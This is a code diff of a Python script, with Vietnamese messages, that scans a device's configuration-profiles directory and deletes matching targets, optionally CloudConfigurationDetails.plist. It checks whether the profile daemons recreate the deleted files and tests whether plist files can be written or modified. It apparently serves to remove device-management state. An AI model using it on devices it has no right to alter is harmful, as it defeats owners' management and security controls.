+            os.close(fd)
+            results["open_rdwr"] = "OK (có thể sửa file này)"
+        except PermissionError as e:
+            results["open_rdwr"] = f"DENIED errno={e.errno}"
+        except OSError as e:
+            results["open_rdwr"] = f"ERR {e}"
+    finally:
+        release(h)
+    return results
 
 def main():
-    ap = argparse.ArgumentParser(prog="wqfiles_port.py")
-    ap.add_argument("--path", action="append", default=[],
-                    help=f"đường dẫn plist (mặc định: {DEFAULT_PLIST})")
-    ap.add_argument("--dry-run", action="store_true", help="không ghi gì")
-    ap.add_argument("--verify-only", action="store_true", help="chỉ đọc + verify")
-    ap.add_argument("--plan-only", action="store_true", help="chỉ in kế hoạch")
-    ap.add_argument("--phase1-only", action="store_true", help="chỉ Phase 1")
-    ap.add_argument("--phase2-only", action="store_true", help="chỉ Phase 2")
-    ap.add_argument("--timeout", type=int, default=8,
-                    help="timeout query giây (0 = không giới hạn; mặc định 8)")
-    ap.add_argument("--trace", action="store_true", help="in chi tiết")
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--test-write", action="store_true")
+    ap.add_argument("--test-modify", action="store_true")
+    ap.add_argument("--dry-run", action="store_true", help="chỉ liệt kê target, không xóa")
+    ap.add_argument("--delete", action="store_true", help="xóa các target khớp")
+    ap.add_argument("--include-cloud", action="store_true", help="cho phép xóa cả CloudConfigurationDetails.plist")
+    ap.add_argument("--wait", type=int, default=2, help="giây chờ trước khi kiểm tra respawn")
+    ap.add_argument("--max-depth", type=int, default=5)
+    ap.add_argument("--no-extra-roots", action="store_true")
     args = ap.parse_args()
 
-    global TRACE, _QUERY_TIMEOUT
-    TRACE = args.trace
-    _QUERY_TIMEOUT = args.timeout
+    p("=== test_configprofiles_area v2 ===")
+    p(f"uid={os.getuid()} pid={os.getpid()}")
+    p(f"root: {ROOT}")
+    p(f"AppGroup: {resolve_appname()}")
+    p(f"CACHES: {CACHES}\n")
 
-    paths = args.path or [DEFAULT_PLIST]
+    roots = [ROOT]
+    if not args.no_extra_roots:
+        for r in EXTRA_ROOTS:
+            if os.path.exists(r):
+                roots.append(r)
 
-    if args.dry_run:
-        print("[*] DRY-RUN toàn bộ.")
-    if TRACE:
-        print(f"[*] TRACE bật. timeout query = {_QUERY_TIMEOUT}s")
+    files = []
+    stats = {"dirs": 0, "files": 0, "stubs": 0, "errors": 0}
 
-    results = []
-    for p in paths:
-        r = process(
-            p,
-            dry_run=args.dry_run,
-            verify_only=args.verify_only,
-            phase1_only=args.phase1_only,
-            phase2_only=args.phase2_only,
-            plan_only=args.plan_only,
-        )
-        results.append((p, r))
+    for r in roots:
+        p(f"{'='*70}")
+        p(f"QUÉT CÂY: {r}")
+        p(f"{'='*70}")
+        scan_tree(r, 0, args.max_depth, files, stats)
 
-    print("\n" + "=" * 60)
-    print("TỔNG KẾT")
-    print("=" * 60)
-    ok = partial = fail = 0
-    for p, r in results:
-        st = r.get("status")
-        if st == "SUCCESS": ok += 1
-        elif st == "PARTIAL": partial += 1
-        else: fail += 1
-        print(f"  [{st}] {p} — {r.get('reason', '')}")
-    print(f"\n  SUCCESS={ok}  PARTIAL={partial}  FAILED={fail}")
-    if fail == 0 and partial == 0:
-        print("\n[SUCCESS] Hoàn tất.")
-        sys.exit(0)
-    elif fail == 0:
-        print("\n[PARTIAL] Có phần chưa đạt — xem chi tiết.")
-        sys.exit(1)
+    p(f"\nStats: {stats['dirs']} dirs, {stats['files']} files, "
+      f"{stats['stubs']} stubs, {stats['errors']} errors")
+
+    p(f"\n{'='*70}")
+    p(f"TẤT CẢ FILE ({len(files)})")
+    p(f"{'='*70}")
+    for f in sorted(files, key=lambda x: x["path"]):
+        kind = "DIR" if f.get("is_dir") else f["ext"]
+        p(f"  {kind:8} {f['size']:>9} B  uid={f['uid']}  {f['path']}")
+
+    targets = [f for f in files if is_target(f["name"], args.include_cloud)]
+    p(f"\n{'='*70}")
+    p(f"TARGET SẼ XỬ LÝ ({len(targets)})")
+    p(f"{'='*70}")
+    for t in targets:
+        kind = "DIR" if t.get("is_dir") else "FILE"
+        p(f"  [{kind}] {t['path']}")
+
+    if args.dry_run or not args.delete:
+        p("\n[*] Chưa xóa (dùng --delete để xóa thật).")
     else:
-        print("\n[FAILED] Có lỗi — xem chi tiết.")
-        sys.exit(1)
+        p(f"\n{'='*70}")
+        p("XÓA TARGET")
+        p(f"{'='*70}")
+        deleted, failed = [], []
+        for t in targets:
+            ok, reason = delete_path(t)
+            ex = check_exists(t["path"])
+            p(f"  [{'OK' if ok else 'FAIL'}] {t['path']} — {reason}, exists_after={ex}")
+            if ok and ex is False:
+                deleted.append(t)
+            else:
+                failed.append((t, reason, ex))
+
+        p(f"\n[*] Chờ {args.wait}s kiểm tra daemon tái tạo...")
+        if args.wait > 0:
+            time.sleep(args.wait)
+
+        p(f"\n{'='*70}")
+        p("RESPAWN CHECK")
+        p(f"{'='*70}")
+        respawned = []
+        for t in deleted:
+            ex = check_exists(t["path"])
+            if ex:
+                p(f"  [RESPAWNED] {t['path']}")
+                respawned.append(t)
+            else:
+                p(f"  [GONE OK]   {t['path']}")
+
+        p(f"\n{'='*70}")
+        p("TỔNG KẾT XÓA")
+        p(f"{'='*70}")
+        p(f"  Targets   : {len(targets)}")
+        p(f"  Deleted   : {len(deleted)}")
+        p(f"  Failed    : {len(failed)}")
+        p(f"  Respawned : {len(respawned)}")
+        if failed:
+            p("\n[!] Lỗi:")
+            for t, reason, ex in failed:
+                p(f"    - {t['path']} ({reason}, exists={ex})")
+        if respawned:
+            p("\n[!] Bị daemon tái tạo ngay:")
+            for t in respawned:
+                p(f"    - {t['path']}")
+            p("    -> profiled/mc_mobile_tunnel giữ state trong RAM và ghi đè lại.")
+
+    if args.test_write:
+        p(f"\n{'='*70}")
+        p("TEST GHI + XÓA FILE TẠM")
+        p(f"{'='*70}")
+        test_dirs = [ROOT]
+        for f in files:
+            d = os.path.dirname(f["path"])
+            if d not in test_dirs:
+                test_dirs.append(d)
+        for d in test_dirs:
+            res = test_write_delete(d, "test")
+            p(f"\n  [{d}]")
+            for k, v in res.items():
+                p(f"    {k}: {v}")
+
+    if args.test_modify:
+        p(f"\n{'='*70}")
+        p("TEST OPEN O_RDWR TRÊN CÁC FILE PLIST")
+        p(f"{'='*70}")
+        plist_files = [f for f in files if f["ext"] == ".plist"]
+        for f in sorted(plist_files, key=lambda x: -x["size"])[:10]:
+            res = test_modify_existing(f["path"])
+            p(f"\n  [{f['size']} B] {f['path']}")
+            for k, v in res.items():
+                p(f"    {k}: {v}")
+
+    p("\n=== done ===")
 
 if __name__ == "__main__":
     main()
